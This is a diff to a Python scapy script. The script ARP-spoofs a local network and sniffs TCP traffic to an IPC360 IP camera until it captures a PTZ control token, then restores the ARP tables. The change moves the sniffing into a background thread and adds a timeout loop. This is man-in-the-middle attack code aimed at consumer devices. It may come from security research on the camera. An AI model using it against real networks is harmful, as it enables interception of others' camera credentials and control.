@@ -110,19 +110,26 @@ def main():
     signal.signal(signal.SIGTERM, on_signal)
 
     threading.Thread(target=spoof_loop, daemon=True).start()
+    threading.Thread(
+        target=lambda: sniff(
+            iface=iface,
+            filter=f"host {camera_ip} and tcp and not port 554",
+            prn=on_packet,
+            store=False,
+            stop_filter=lambda _: not running or token_found.is_set(),
+        ),
+        daemon=True,
+    ).start()
 
     print(f"\nWaiting for PTZ traffic (timeout: {args.timeout}s)...")
     print("→ Open IPC360 app and move the camera now\n")
 
     try:
-        sniff(
-            iface=iface,
-            filter=f"host {camera_ip} and tcp and not port 554",
-            prn=on_packet,
-            store=False,
-            timeout=args.timeout,
-            stop_filter=lambda _: token_found.is_set(),
-        )
+        deadline = time.time() + args.timeout
+        while running and not token_found.is_set() and time.time() < deadline:
+            time.sleep(0.2)
+    except KeyboardInterrupt:
+        pass
     finally:
         running = False
         print("\nRestoring ARP tables...", flush=True)
